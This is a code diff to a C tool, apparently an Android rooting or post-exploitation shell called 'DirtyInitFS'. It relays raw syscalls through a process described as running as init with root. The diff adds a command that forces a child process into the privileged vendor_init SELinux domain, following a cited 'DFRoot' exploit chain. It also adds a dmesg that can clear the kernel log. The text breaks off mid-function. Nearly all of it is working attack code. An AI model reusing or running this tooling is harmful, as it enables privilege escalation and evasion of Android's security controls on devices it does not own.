@@ -44,6 +44,12 @@
 #include <sys/wait.h>
 #include <dirent.h>
 #include <sys/uio.h>
+#include <netinet/in.h>   /* sockaddr_in, htons, INADDR_LOOPBACK — TCP relay */
+#include <sys/syscall.h>  /* syscall() for memfd_create — output redirect capture */
+#ifndef __NR_memfd_create
+#define __NR_memfd_create 279  /* arm64 */
+#endif
+#include <arpa/inet.h>    /* inet_ntoa (diagnostic only) — TCP relay */
 /* Logcat output via logd socket — no liblog needed for static binary.
  * Writes directly to /dev/socket/logdw using Android's logd wire protocol.
  * Visible in `adb logcat -s "🔵 DirtyInitFS"`.
@@ -191,6 +197,8 @@ static void ovlog_write(int prio, const char *fmt, ...) {
 #define SYS_prlimit64   261
 #define SYS_setns       268
 #define SYS_finit_module 273
+#define SYS_capget      90   /* ARM64: get process capabilities (v3 header + data) */
+#define SYS_capset      91   /* ARM64: set process capabilities (v3 header + data) */
 
 /* clone flags */
 #define MY_CLONE_VFORK  0x00004000
@@ -203,6 +211,7 @@ static void ovlog_write(int prio, const char *fmt, ...) {
 #define MY_O_CREAT      0x40
 #define MY_O_TRUNC      0x200
 #define MY_O_APPEND     0x400
+#define MY_O_NONBLOCK   0x800
 #define MY_O_DIRECTORY  0x4000
 
 /* flags bits for data-area pointer fixup — bits 0-4 tell the relay payload
@@ -998,6 +1007,33 @@ static int64_t relay_mknodat(int sock, const char *path, uint32_t mode, uint64_t
                         dbuf, plen, NULL, 0);
 }
 
+static int64_t relay_connect_unix(int rsock, int64_t fd, const char *path) {
+    uint8_t dbuf[DATA_SIZE];
+    memset(dbuf, 0, sizeof(dbuf));
+
+    size_t addrlen;
+    if (path[0] == '@') {
+        dbuf[0] = MY_AF_UNIX; dbuf[1] = 0;
+        size_t nlen = strlen(path + 1);
+        if (nlen > 105) nlen = 105;
+        memcpy(dbuf + 3, path + 1, nlen);
+        addrlen = 2 + 1 + nlen;
+    } else {
+        dbuf[0] = MY_AF_UNIX; dbuf[1] = 0;
+        size_t plen = strlen(path);
+        if (plen >= 108) plen = 107;
+        memcpy(dbuf + 2, path, plen);
+        addrlen = 2 + plen + 1;
+    }
+
+    return send_syscall(rsock, SYS_connect,
+                        (uint64_t)fd, 0, (uint64_t)addrlen,
+                        0, 0, 0,
+                        FLAG_X1_DATA,
+                        dbuf, addrlen,
+                        NULL, 0);
+}
+
 static int64_t relay_lgetxattr(int sock, const char *path, const char *name,
                                 void *value, size_t vsize) {
     size_t plen = strlen(path) + 1;
@@ -1130,7 +1166,6 @@ static ssize_t relay_read_file(int sock, const char *path, uint8_t **out, size_t
         int64_t n = relay_read(sock, fd, buf + total, want);
         if (n <= 0) break;
         total += (size_t)n;
-        if ((size_t)n < want) break;
     }
 
     relay_close(sock, fd);
@@ -1162,7 +1197,6 @@ static int relay_cat_file(int sock, const char *path) {
         int64_t n = relay_read(sock, fd, buf, DATA_SIZE);
         if (n <= 0) break;
         fwrite(buf, 1, (size_t)n, stdout);
-        if ((size_t)n < DATA_SIZE) break;
     }
 
     relay_close(sock, fd);
@@ -1283,33 +1317,8 @@ static int parse_args(char *line, char *argv[]) {
     return argc;
 }
 
-/*
- * Check if a string matches a redirect operator. Returns:
- *   0 = not a redirect
- *   1 = '>' (truncate)
- *   2 = '>>' (append)
- */
-static int check_redirect(const char *s) {
-    if (s[0] == '>' && s[1] == '>') return 2;
-    if (s[0] == '>') return 1;
-    return 0;
-}
-
-/*
- * Scan argv for redirect operator. Returns index of '>' or '>>' token,
- * or -1 if not found. Sets *redir_type to 1 (truncate) or 2 (append).
- */
-static int find_redirect(int argc, char *argv[], int *redir_type) {
-    for (int i = 0; i < argc; i++) {
-        int r = check_redirect(argv[i]);
-        if (r > 0) {
-            *redir_type = r;
-            return i;
-        }
-    }
-    *redir_type = 0;
-    return -1;
-}
+/* check_redirect / find_redirect removed — redirect handling is now universal
+ * in dispatch_line via handle_redirect(). No per-command redirect code needed. */
 
 /* ═══════════════════════════════════════════════════════════════════════════
  * Stat formatting helpers
@@ -2826,68 +2835,41 @@ static int cmd_cat(int sock, int argc, char *argv[]) {
         return 1;
     }
 
-    int redir_type = 0;
-    int redir_idx = find_redirect(argc, argv, &redir_type);
-    const char *redir_file = NULL;
-    int src_end = argc;
+    for (int fi = 1; fi < argc; fi++) {
+        char abs_src[CWD_SIZE];
+        resolve_path(argv[fi], abs_src);
 
-    if (redir_idx > 0 && redir_idx + 1 < argc) {
-        redir_file = argv[redir_idx + 1];
-        src_end = redir_idx;
-    }
+        int is_stream = (strncmp(abs_src, "/proc/", 6) == 0 ||
+                         strncmp(abs_src, "/dev/", 5) == 0 ||
+                         strncmp(abs_src, "/sys/", 5) == 0);
 
-    char abs_src[CWD_SIZE];
-    resolve_path(argv[1], abs_src);
+        int oflags = MY_O_RDONLY;
+        if (is_stream) oflags |= MY_O_NONBLOCK;
 
-    int64_t fd = relay_openat(sock, abs_src, MY_O_RDONLY, 0);
-    if (fd < 0) {
-        int e = (int)(-(int64_t)fd);
-        fprintf(stderr, "cat: %s: %s\n", abs_src, errno_str(e));
-        return 1;
-    }
-
-    int64_t dst_fd = -1;
-    if (redir_file) {
-        char abs_dst[CWD_SIZE];
-        resolve_path(redir_file, abs_dst);
-        int oflags = MY_O_WRONLY | MY_O_CREAT;
-        if (redir_type == 1) oflags |= MY_O_TRUNC;
-        else oflags |= MY_O_APPEND;
-
-        dst_fd = relay_openat(sock, abs_dst, oflags, 0644);
-        if (dst_fd < 0) {
-            int e = (int)(-(int64_t)dst_fd);
-            fprintf(stderr, "cat: %s: %s\n", redir_file, errno_str(e));
-            relay_close(sock, fd);
+        int64_t fd = relay_openat(sock, abs_src, oflags, 0);
+        if (fd < 0) {
+            fprintf(stderr, "cat: %s: %s\n", abs_src, errno_str((int)(-fd)));
             return 1;
         }
-    }
 
-    size_t total = 0;
-    for (;;) {
-        if (g_sigint) { g_sigint = 0; break; }
-
-        uint8_t buf[DATA_SIZE];
-        int64_t n = relay_read(sock, fd, buf, DATA_SIZE);
-        if (n <= 0) break;
-
-        if (dst_fd >= 0) {
-            relay_write(sock, dst_fd, buf, (size_t)n);
-        } else {
+        for (;;) {
+            if (g_sigint) { g_sigint = 0; break; }
+            uint8_t buf[DATA_SIZE];
+            int64_t n = relay_read(sock, fd, buf, DATA_SIZE);
+            if (n == -11 && is_stream) {
+                fflush(stdout);
+                usleep(100000);
+                continue;
+            }
+            if (n <= 0) break;
             fwrite(buf, 1, (size_t)n, stdout);
+            if (is_stream) fflush(stdout);
         }
-        total += (size_t)n;
 
-        if ((size_t)n < DATA_SIZE) break;
+        relay_close(sock, fd);
     }
 
-    relay_close(sock, fd);
-    if (dst_fd >= 0) relay_close(sock, dst_fd);
-
-    if (!redir_file) fflush(stdout);
-
-    (void)src_end;
-    (void)total;
+    fflush(stdout);
     return 0;
 }
 
@@ -2932,7 +2914,6 @@ static void cp_file(int sock, const char *src, const char *dst) {
         if (n <= 0) break;
         int64_t w = relay_write(sock, dst_fd, buf, (size_t)n);
         if (w < 0) { fprintf(stderr, "cp: write error: %s\n", errno_str((int)(-w))); break; }
-        if ((size_t)n < DATA_SIZE) break;
     }
     relay_close(sock, src_fd);
     relay_close(sock, dst_fd);
@@ -3075,7 +3056,6 @@ static int cmd_mv(int sock, int argc, char *argv[]) {
 
         int64_t w = relay_write(sock, dst_fd, buf, (size_t)n);
         if (w < 0) { copy_ok = 0; break; }
-        if ((size_t)n < DATA_SIZE) break;
     }
 
     relay_close(sock, src_fd);
@@ -3622,44 +3602,12 @@ static int cmd_touch(int sock, int argc, char *argv[]) {
 }
 
 static int cmd_echo(int sock, int argc, char *argv[]) {
-    int redir_type = 0;
-    int redir_idx = find_redirect(argc, argv, &redir_type);
-    const char *redir_file = NULL;
-    int text_end = argc;
-
-    if (redir_idx > 0 && redir_idx + 1 < argc) {
-        redir_file = argv[redir_idx + 1];
-        text_end = redir_idx;
+    (void)sock;
+    for (int i = 1; i < argc; i++) {
+        if (i > 1) putchar(' ');
+        fputs(argv[i], stdout);
     }
-
-    char text[DATA_SIZE];
-    text[0] = '\0';
-    for (int i = 1; i < text_end; i++) {
-        if (i > 1) strncat(text, " ", DATA_SIZE - strlen(text) - 1);
-        strncat(text, argv[i], DATA_SIZE - strlen(text) - 1);
-    }
-    strncat(text, "\n", DATA_SIZE - strlen(text) - 1);
-
-    if (!redir_file) {
-        printf("%s", text);
-        return 0;
-    }
-
-    char abs_dst[CWD_SIZE];
-    resolve_path(redir_file, abs_dst);
-
-    int oflags = MY_O_WRONLY | MY_O_CREAT;
-    if (redir_type == 1) oflags |= MY_O_TRUNC;
-    else oflags |= MY_O_APPEND;
-
-    int64_t fd = relay_openat(sock, abs_dst, oflags, 0644);
-    if (fd < 0) {
-        fprintf(stderr, "echo: %s: %s\n", abs_dst, errno_str((int)(-fd)));
-        return 1;
-    }
-
-    relay_write(sock, fd, text, strlen(text));
-    relay_close(sock, fd);
+    putchar('\n');
     return 0;
 }
 
@@ -3858,7 +3806,6 @@ static int cmd_mount(int sock, int argc, char *argv[]) {
             int64_t n = relay_read(sock, fd, buf, DATA_SIZE);
             if (n <= 0) break;
             fwrite(buf, 1, (size_t)n, stdout);
-            if ((size_t)n < DATA_SIZE) break;
         }
         relay_close(sock, fd);
         fflush(stdout);
@@ -5754,6 +5701,419 @@ cleanup:
 
 
 /* ═══════════════════════════════════════════════════════════════════════════
+ * cmd_vendor_init — One-shot exec as the vendor_init SELinux domain
+ * ═══════════════════════════════════════════════════════════════════════════
+ *
+ * Based on DFRoot's libcxx.S stage1 fork pattern (NOT dexec's CLONE_VFORK).
+ * DFRoot forks with clone(SIGCHLD) — no VFORK — parent returns immediately,
+ * child does setexeccon + execve independently.
+ *
+ * For the relay, clone(SIGCHLD) without VFORK means BOTH parent and child
+ * continue the relay loop and write responses to the same socket. The client
+ * handles this dual-response by:
+ *   1. Reading TWO response pages after clone (one from each process)
+ *   2. Sending a getpid probe to identify which process is the next reader
+ *   3. Steering the execve page to the grandchild using FIFO read ordering
+ *   4. After execve succeeds (no response), the parent is the sole relay
+ *
+ * SELinux transition: vendor_init entrypoint is init_exec only
+ * (/init, /system/bin/init). Other binaries get EACCES.
+ *
+ * References:
+ *   DFRoot libcxx.S:66-117 — clone(SIGCHLD), setexeccon, execve pattern
+ *   DFRoot DFROOT_LSPROMISE_CHAIN_ANALYSIS.md — full chain documentation
+ * ═══════════════════════════════════════════════════════════════════════════ */
+static int cmd_vendor_init(int sock, int argc, char *argv[]) {
+    if (argc < 2) {
+        fprintf(stderr,
+            "vendor_init — exec a binary as the vendor_init SELinux domain\n"
+            "\n"
+            "Usage:\n"
+            "  vendor_init <binary> [args...]\n"
+            "\n"
+            "IMPORTANT: vendor_init only accepts init_exec-labeled binaries\n"
+            "as entrypoints (/init or /system/bin/init).\n"
+        );
+        return 1;
+    }
+
+    static const char vi_domain[]  = "vendor_init";
+    static const char vi_context[] = "u:r:vendor_init:s0";
+
+    /* ── Defensive clear of stale exec context ── */
+    setexeccon_relay(sock, "");
+
+    /* ── Resolve and validate binary ── */
+    char exec_binary[CWD_SIZE];
+    if (resolve_binary_path(sock, argv[1], exec_binary, sizeof(exec_binary)) < 0)
+        return 1;
+
+    {
+        uint8_t statbuf[128];
+        memset(statbuf, 0, sizeof(statbuf));
+        int64_t st = relay_fstatat(sock, exec_binary, statbuf, sizeof(statbuf));
+        if (st < 0) {
+            fprintf(stderr, "vendor_init: %s: %s\n",
+                    exec_binary, errno_str((int)(-st)));
+            return 1;
+        }
+        uint32_t mode = unpack_u32(statbuf + 16);
+        if ((mode & 0xF000) != 0x8000) {
+            fprintf(stderr, "vendor_init: %s: not a regular file\n", exec_binary);
+            return 1;
+        }
+        if (!(mode & 0111)) {
+            fprintf(stderr, "vendor_init: %s: not executable\n", exec_binary);
+            return 1;
+        }
+    }
+
+    printf("[*] vendor_init: %s -> %s\n", exec_binary, vi_context);
+
+    uint64_t data_base = discover_data_base(sock);
+    if (data_base == 0) return 1;
+
+    int ret = 1;
+    int64_t logdw_fd = -1;
+    pid_t logcat_pid = 0;
+    int64_t grandchild_pid = 0;
+
+    /* ── Set exec context BEFORE clone ──
+     * DFRoot libcxx.S:90-102: child inherits the exec context set by
+     * the parent. The next execve in the child transitions to vendor_init. */
+    if (setexeccon_relay(sock, vi_context) < 0) {
+        fprintf(stderr, "vendor_init: setexeccon failed\n");
+        goto vi_cleanup;
+    }
+
+    logdw_fd = logdw_open(sock);
+    if (logdw_fd < 0)
+        fprintf(stderr, "vendor_init: logdw open failed (markers disabled)\n");
+
+    char marker_msg[512];
+    snprintf(marker_msg, sizeof(marker_msg),
+             "\xF0\x9F\x94\xB5 START vendor_init: %s [%s]",
+             exec_binary, vi_domain);
+    logdw_write_marker(sock, logdw_fd, marker_msg);
+
+    struct timespec local_ts;
+    clock_gettime(CLOCK_REALTIME, &local_ts);
+    struct tm *tm_val = localtime(&local_ts.tv_sec);
+    char ts_str[40];
+    strftime(ts_str, sizeof(ts_str), "%m-%d %H:%M:%S", tm_val);
+    char ts_full[48];
+    snprintf(ts_full, sizeof(ts_full), "%s.%03ld",
+             ts_str, local_ts.tv_nsec / 1000000);
+
+    /* Pre-read file label for EACCES diagnostic (before clone) */
+    char exec_filecon[256];
+    memset(exec_filecon, 0, sizeof(exec_filecon));
+    {
+        int64_t lr = relay_lgetxattr(sock, exec_binary,
+            "security.selinux", exec_filecon, sizeof(exec_filecon) - 1);
+        if (lr > 0) {
+            exec_filecon[lr] = '\0';
+            while (lr > 0 && (exec_filecon[lr-1] == '\n' ||
+                              exec_filecon[lr-1] == '\0'))
+                exec_filecon[--lr] = '\0';
+        } else {
+            strcpy(exec_filecon, "(unknown)");
+        }
+    }
+
+    /* ── Get parent relay PID before clone ──
+     * Needed to identify which process responds to our probes after clone. */
+    int64_t parent_relay_pid = send_syscall(sock, SYS_getpid,
+        0, 0, 0, 0, 0, 0, 0, NULL, 0, NULL, 0);
+    if (parent_relay_pid <= 0) {
+        fprintf(stderr, "vendor_init: getpid failed\n");
+        goto vi_cleanup;
+    }
+
+    /* ═══════════════════════════════════════════════════════════════════
+     * DFRoot fork protocol: clone(SIGCHLD) — NO VFORK
+     *
+     * Unlike dexec's CLONE_VFORK (which suspends the parent), this uses
+     * plain SIGCHLD per DFRoot libcxx.S:75-84. Both parent and grandchild
+     * continue the relay loop and BOTH write a response to the socket.
+     *
+     * We handle the dual-response manually with raw send_full/recv_full
+     * (send_syscall expects one response per call — wrong for non-VFORK).
+     * ═══════════════════════════════════════════════════════════════════ */
+    {
+        uint8_t clone_page[PAGE_SIZE];
+        memset(clone_page, 0, PAGE_SIZE);
+        pack_u64(clone_page + 0,  SYS_clone);
+        pack_u64(clone_page + 8,  MY_SIGCHLD);  /* x0: flags = SIGCHLD only */
+        /* x1-x5 = 0 (stack=0 → share parent's, no ptid/ctid/newtls) */
+        /* No FLAG bits — all args are literals, not data-area offsets */
+
+        if (send_full(sock, clone_page, PAGE_SIZE) < 0) {
+            fprintf(stderr, "vendor_init: clone send failed\n");
+            goto vi_cleanup;
+        }
+
+        /* Read TWO responses: both parent and grandchild write back.
+         * One response is 0 (grandchild's clone return), the other is
+         * grandchild_pid (parent's clone return). Order depends on
+         * kernel scheduling. */
+        uint8_t resp1[PAGE_SIZE], resp2[PAGE_SIZE];
+        if (recv_full(sock, resp1, PAGE_SIZE) < 0) {
+            fprintf(stderr, "vendor_init: clone recv #1 failed\n");
+            goto vi_cleanup;
+        }
+        if (recv_full(sock, resp2, PAGE_SIZE) < 0) {
+            fprintf(stderr, "vendor_init: clone recv #2 failed\n");
+            goto vi_cleanup;
+        }
+
+        int64_t r1 = unpack_i64(resp1);
+        int64_t r2 = unpack_i64(resp2);
+
+        /* Either r1 or r2 is the grandchild PID (positive), the other is 0 */
+        if (r1 < 0 || r2 < 0) {
+            int64_t err = (r1 < 0) ? r1 : r2;
+            fprintf(stderr, "vendor_init: clone: %s\n", errno_str((int)(-err)));
+            goto vi_cleanup;
+        }
+        grandchild_pid = (r1 > 0) ? r1 : r2;
+        if (grandchild_pid <= 0) {
+            fprintf(stderr, "vendor_init: clone returned no child PID\n");
+            goto vi_cleanup;
+        }
+        printf("[*] vendor_init: forked grandchild %lld\n", (long long)grandchild_pid);
+    }
+
+    /* ═══════════════════════════════════════════════════════════════════
+     * Steer execve to the grandchild using PID-probe technique.
+     *
+     * After clone, both parent and grandchild block on read(sock).
+     * The kernel wakes the LONGEST-WAITING reader first (FIFO ordering
+     * on Unix domain SOCK_STREAM). We send a getpid probe; whichever
+     * process answers first, we know the OTHER is still waiting and will
+     * get the NEXT page we send.
+     *
+     * If parent answered the probe: grandchild is the longer-waiter.
+     *   → Send execve next → grandchild gets it.
+     * If grandchild answered the probe: parent is the longer-waiter.
+     *   → Send another probe to consume parent's read.
+     *   → Now grandchild re-entered read and is the longer-waiter.
+     *   → Send execve → grandchild gets it.
+     * ═══════════════════════════════════════════════════════════════════ */
+    {
+        int64_t probe_pid = send_syscall(sock, SYS_getpid,
+            0, 0, 0, 0, 0, 0, 0, NULL, 0, NULL, 0);
+
+        if (probe_pid != parent_relay_pid) {
+            /* Grandchild answered — parent is the longer-waiter.
+             * Send another probe to consume parent's read, then
+             * grandchild will be the next reader. */
+            send_syscall(sock, SYS_getpid,
+                0, 0, 0, 0, 0, 0, 0, NULL, 0, NULL, 0);
+        }
+        /* Now grandchild is the longest-waiting reader. */
+    }
+
+    /* ═══════════════════════════════════════════════════════════════════
+     * Send execve to the grandchild.
+     *
+     * The grandchild calls execve → transitions to vendor_init.
+     * On success, execve NEVER returns — the grandchild is replaced.
+     * No response is written. We detect success by a recv timeout.
+     * On failure, the grandchild writes an error response.
+     * ═══════════════════════════════════════════════════════════════════ */
+    {
+        uint8_t page[PAGE_SIZE];
+        memset(page, 0, PAGE_SIZE);
+
+        int str_off = 0;
+        int str_offsets[MAX_ARGS];
+        int exec_argc = argc - 1;
+
+        if (exec_argc > MAX_ARGS - 1 ||
+            2048 + ((size_t)exec_argc + 1) * 8 > DATA_SIZE) {
+            fprintf(stderr, "vendor_init: too many arguments (%d)\n", exec_argc);
+            goto vi_abort_grandchild;
+        }
+
+        uint8_t *data = page + DATA_OFFSET;
+
+        size_t blen = strlen(exec_binary) + 1;
+        if (blen > 2048) {
+            fprintf(stderr, "vendor_init: path too long\n");
+            goto vi_abort_grandchild;
+        }
+        memcpy(data, exec_binary, blen);
+
+        str_off = (int)blen;
+        for (int i = 0; i < exec_argc; i++) {
+            const char *arg = argv[1 + i];
+            size_t alen = strlen(arg) + 1;
+            if (str_off + (int)alen > 2048) {
+                fprintf(stderr, "vendor_init: argv too large\n");
+                goto vi_abort_grandchild;
+            }
+            str_offsets[i] = str_off;
+            memcpy(data + str_off, arg, alen);
+            str_off += (int)alen;
+        }
+
+        for (int i = 0; i < exec_argc; i++)
+            pack_u64(data + 2048 + i * 8, data_base + (uint64_t)str_offsets[i]);
+        pack_u64(data + 2048 + exec_argc * 8, 0);
+
+        pack_u64(page + 0,  SYS_execve);
+        pack_u64(page + 8,  0);            /* x0: path at data+0 */
+        pack_u64(page + 16, 2048);         /* x1: argv at data+2048 */
+        pack_u64(page + 24, 0);            /* x2: envp = NULL */
+        pack_u32(page + 56, FLAG_X0_DATA | FLAG_X1_DATA);
+
+        if (send_full(sock, page, PAGE_SIZE) < 0) {
+            fprintf(stderr, "vendor_init: execve send failed\n");
+            goto vi_cleanup;
+        }
+
+        /* Try to read response with short timeout.
+         * Success: execve replaced the process → no response → timeout.
+         * Failure: grandchild writes error response. */
+        fd_set rfds;
+        struct timeval tv;
+        FD_ZERO(&rfds);
+        FD_SET(sock, &rfds);
+        tv.tv_sec = 3;
+        tv.tv_usec = 0;
+
+        int sel = select(sock + 1, &rfds, NULL, NULL, &tv);
+        if (sel > 0) {
+            /* Got a response — execve FAILED */
+            uint8_t resp[PAGE_SIZE];
+            if (recv_full(sock, resp, PAGE_SIZE) < 0) {
+                fprintf(stderr, "vendor_init: execve recv failed\n");
+                goto vi_cleanup;
+            }
+            int64_t exec_ret = unpack_i64(resp);
+            int eno = (int)(-exec_ret);
+            fprintf(stderr, "vendor_init: execve: %s\n", errno_str(eno));
+            if (eno == 13 /* EACCES */) {
+                fprintf(stderr,
+                    "\n"
+                    "  SELinux entrypoint check failed.\n"
+                    "  Target domain:  %s\n"
+                    "  Exec binary:    %s\n"
+                    "  Binary label:   %s\n"
+                    "\n"
+                    "  vendor_init only accepts init_exec-labeled binaries.\n"
+                    "  Valid: /init or /system/bin/init\n"
+                    "\n",
+                    vi_context, exec_binary, exec_filecon);
+            }
+            goto vi_abort_grandchild;
+        }
+
+        /* Timeout — execve succeeded. Grandchild is now vendor_init.
+         * The parent relay process is still in the loop, waiting on read.
+         * Consume the parent's stale read by sending a harmless probe. */
+        printf("[%lld] %s [%s]\n", (long long)grandchild_pid,
+               exec_binary, vi_domain);
+    }
+
+    /* ── Parent is now the sole relay process ──
+     * The grandchild exec'd successfully. The parent was blocking on
+     * read() and is now the only process in the relay loop. Resume
+     * normal send_syscall protocol. */
+
+    /* Fork client-side logcat filtered by vendor_init */
+    logcat_pid = fork();
+    if (logcat_pid == 0) {
+        char filter_cmd[1024];
+        snprintf(filter_cmd, sizeof(filter_cmd),
+            "exec logcat -b all -T '%s' -v brief"
+            " | grep --line-buffered -iE '%s|\xF0\x9F\x94\xB5'",
+            ts_full, vi_domain);
+        execlp("sh", "sh", "-c", filter_cmd, NULL);
+        _exit(127);
+    }
+    if (logcat_pid > 0) track_child(logcat_pid);
+
+    /* Wait for grandchild (now vendor_init) to finish.
+     * Parent can wait4 because grandchild is its direct child. */
+    {
+        uint8_t wbuf[4];
+        int64_t wr = send_syscall(sock, SYS_wait4,
+            (uint64_t)grandchild_pid, 0, MY_WNOHANG, 0, 0, 0,
+            FLAG_X1_DATA, NULL, 0, wbuf, 4);
+
+        if (wr == 0) {
+            int waited = 0;
+            int intervals[] = {1, 2, 5, 10, 15, 20, 22};
+            int nintervals = 7;
+            for (int iv = 0; iv < nintervals && wr == 0; iv++) {
+                sleep((unsigned)intervals[iv]);
+                waited += intervals[iv];
+                wr = send_syscall(sock, SYS_wait4,
+                    (uint64_t)grandchild_pid, 0, MY_WNOHANG, 0, 0, 0,
+                    FLAG_X1_DATA, NULL, 0, wbuf, 4);
+            }
+            if (wr == 0) {
+                fprintf(stderr,
+                    "vendor_init: child %lld timed out after %ds, sending SIGKILL\n",
+                    (long long)grandchild_pid, waited);
+                relay_kill(sock, (int)grandchild_pid, 9);
+                wr = send_syscall(sock, SYS_wait4,
+                    (uint64_t)grandchild_pid, 0, 0, 0, 0, 0,
+                    FLAG_X1_DATA, NULL, 0, wbuf, 4);
+            }
+        }
+
+        if (wr > 0) {
+            uint32_t wstat = unpack_u32(wbuf);
+            if (wstat & 0x7f)
+                printf("[%lld] killed by signal %d\n",
+                       (long long)grandchild_pid, wstat & 0x7f);
+            else
+                printf("[%lld] exited %d\n",
+                       (long long)grandchild_pid, (wstat >> 8) & 0xff);
+        } else if (wr < 0) {
+            fprintf(stderr, "vendor_init: wait4: %s\n", errno_str((int)-wr));
+        }
+    }
+
+    snprintf(marker_msg, sizeof(marker_msg),
+             "\xF0\x9F\x94\xB5 END vendor_init: %s [%s]",
+             exec_binary, vi_domain);
+    logdw_write_marker(sock, logdw_fd, marker_msg);
+
+    ret = 0;
+    goto vi_cleanup;
+
+vi_abort_grandchild:
+    /* Grandchild still alive after failed execve — kill it via relay.
+     * Send exit(1) with FLAG_EXIT to the grandchild, drain its response. */
+    send_syscall(sock, SYS_exit, 1, 0, 0, 0, 0, 0, FLAG_EXIT, NULL, 0, NULL, 0);
+
+vi_cleanup:
+    setexeccon_relay(sock, "");
+
+    if (logdw_fd >= 0)
+        relay_close(sock, logdw_fd);
+
+    if (logcat_pid > 0) {
+        usleep(500000);
+        kill(logcat_pid, SIGTERM);
+        usleep(200000);
+        waitpid(logcat_pid, NULL, WNOHANG);
+        sigset_t block_sigs, old_sigs;
+        sigemptyset(&block_sigs);
+        sigaddset(&block_sigs, SIGCHLD);
+        sigaddset(&block_sigs, SIGALRM);
+        sigprocmask(SIG_BLOCK, &block_sigs, &old_sigs);
+        untrack_child(logcat_pid);
+        sigprocmask(SIG_SETMASK, &old_sigs, NULL);
+    }
+    return ret;
+}
+
+/* ═══════════════════════════════════════════════════════════════════════════
  * NEW COMMANDS — Text Processing
  * ═══════════════════════════════════════════════════════════════════════════ */
 
@@ -5793,7 +6153,6 @@ static int cmd_head(int sock, int argc, char *argv[]) {
             putchar(buf[j]);
             if (buf[j] == '\n') lines_printed++;
         }
-        if ((size_t)n < DATA_SIZE) break;
     }
 
     relay_close(sock, fd);
@@ -6641,7 +7000,6 @@ static int cmd_nl(int sock, int argc, char *argv[]) {
                 if (lpos < (int)sizeof(line) - 1) line[lpos++] = (char)buf[j];
             }
         }
-        if ((size_t)n < DATA_SIZE) break;
     }
     /* Flush partial last line */
     if (lpos > 0) {
@@ -6892,7 +7250,6 @@ static int cmd_strings(int sock, int argc, char *argv[]) {
                 clen = 0;
             }
         }
-        if ((size_t)n < DATA_SIZE) break;
     }
     /* Flush last string */
     if (clen >= min_len) {
@@ -6955,7 +7312,6 @@ static int cmd_xxd(int sock, int argc, char *argv[]) {
             putchar('\n');
         }
         offset += (size_t)n;
-        if ((size_t)n < DATA_SIZE) break;
     }
 
     relay_close(sock, fd);
@@ -7100,7 +7456,6 @@ static int cmd_tee(int sock, int argc, char *argv[]) {
         if (n <= 0) break;
         fwrite(buf, 1, (size_t)n, stdout);
         relay_write(sock, ofd, buf, (size_t)n);
-        if ((size_t)n < DATA_SIZE) break;
     }
 
     relay_close(sock, ifd);
@@ -8167,28 +8522,211 @@ static int cmd_hostname(int sock, int argc, char *argv[]) {
 }
 
 static int cmd_dmesg(int sock, int argc, char *argv[]) {
-    (void)argc; (void)argv;
-    /* Try /proc/kmsg first (needs root, which init has) */
-    int64_t fd = relay_openat(sock, "/dev/kmsg", MY_O_RDONLY, 0);
-    if (fd < 0) {
-        /* Fallback: try syslog via /proc */
-        int e = relay_cat_file(sock, "/proc/kmsg");
-        if (e) fprintf(stderr, "dmesg: cannot read kernel log\n");
-        return e;
+    int flag_c = 0, flag_C = 0, flag_r = 0, flag_t = 0;
+    int flag_T = 1;  /* human-readable timestamps ON by default */
+    int flag_mono = 0, flag_k = 0, flag_pstore = 0;
+    int level = -1;
+    const char *grep_pat = NULL;
+    const char *exclude_pat = NULL;
+    uint8_t level_mask = 0xFF;
+
+    for (int i = 1; i < argc; i++) {
+        if (strcmp(argv[i], "-c") == 0)            flag_c = 1;
+        else if (strcmp(argv[i], "-C") == 0)       flag_C = 1;
+        else if (strcmp(argv[i], "-r") == 0)       flag_r = 1;
+        else if (strcmp(argv[i], "-t") == 0)       flag_t = 1;
+        else if (strcmp(argv[i], "-T") == 0)       flag_T = 1;
+        else if (strcmp(argv[i], "--mono") == 0)   flag_mono = 1;
+        else if (strcmp(argv[i], "-k") == 0)       flag_k = 1;
+        else if (strcmp(argv[i], "--pstore") == 0) flag_pstore = 1;
+        else if (strcmp(argv[i], "-n") == 0 && i + 1 < argc)
+            level = atoi(argv[++i]);
+        else if (strncmp(argv[i], "-n", 2) == 0 && argv[i][2])
+            level = atoi(argv[i] + 2);
+        else if (strcmp(argv[i], "-g") == 0 && i + 1 < argc)
+            grep_pat = argv[++i];
+        else if (strcmp(argv[i], "-v") == 0 && i + 1 < argc)
+            exclude_pat = argv[++i];
+        else if (strcmp(argv[i], "-l") == 0 && i + 1 < argc) {
+            level_mask = 0;
+            const char *lp = argv[++i];
+            while (*lp) {
+                int lv = *lp - '0';
+                if (lv >= 0 && lv <= 7) level_mask |= (1u << lv);
+                lp++;
+                if (*lp == ',') lp++;
+            }
+        }
+        else if (strcmp(argv[i], "-h") == 0 || strcmp(argv[i], "--help") == 0) {
+            printf("dmesg [-Ccrt] [-T] [--mono] [-k] [-g PAT] [-v PAT] [-l LVL] [--pstore]\n"
+                   "  -C         Clear ring buffer\n"
+                   "  -c         Clear after printing\n"
+                   "  -n LEVEL   Set console log LEVEL (1-8)\n"
+                   "  -r         Raw (show facility.level prefix)\n"
+                   "  -t         Suppress timestamps\n"
+                   "  -T         Human-readable timestamps (default)\n"
+                   "  --mono     Monotonic kernel timestamps [sec.usec]\n"
+                   "  -k         Kernel messages only (facility 0)\n"
+                   "  -g PAT     Show only lines containing PAT (case-insensitive)\n"
+                   "  -v PAT     Exclude lines containing PAT (case-insensitive)\n"
+                   "  -l 0,1,2,3 Show only specified levels (0=emerg..7=debug)\n"
+                   "  --pstore   Read previous boot log (console-ramoops)\n");
+            return 0;
+        }
     }
 
-    /* /dev/kmsg is a stream — read with timeout, stop after no data */
-    for (int rounds = 0; rounds < 100; rounds++) {
+    if (flag_mono) flag_T = 0;
+
+    /* -n LEVEL: set console log level via syslog(8) */
+    if (level >= 0) {
+        int64_t ret = send_syscall(sock, SYS_syslog,
+            8, 0, (uint64_t)level, 0, 0, 0, 0, NULL, 0, NULL, 0);
+        if (ret < 0) {
+            fprintf(stderr, "dmesg: klogctl: %s\n", errno_str((int)(-ret)));
+            return 1;
+        }
+        return 0;
+    }
+
+    /* -C: clear ring buffer via syslog(5) */
+    if (flag_C) {
+        int64_t ret = send_syscall(sock, SYS_syslog,
+            5, 0, 0, 0, 0, 0, 0, NULL, 0, NULL, 0);
+        if (ret < 0) {
+            fprintf(stderr, "dmesg: klogctl: %s\n", errno_str((int)(-ret)));
+            return 1;
+        }
+        return 0;
+    }
+
+    /* --pstore: read /sys/fs/pstore/console-ramoops-0 (previous boot log) */
+    if (flag_pstore) {
+        static const char *pstore_paths[] = {
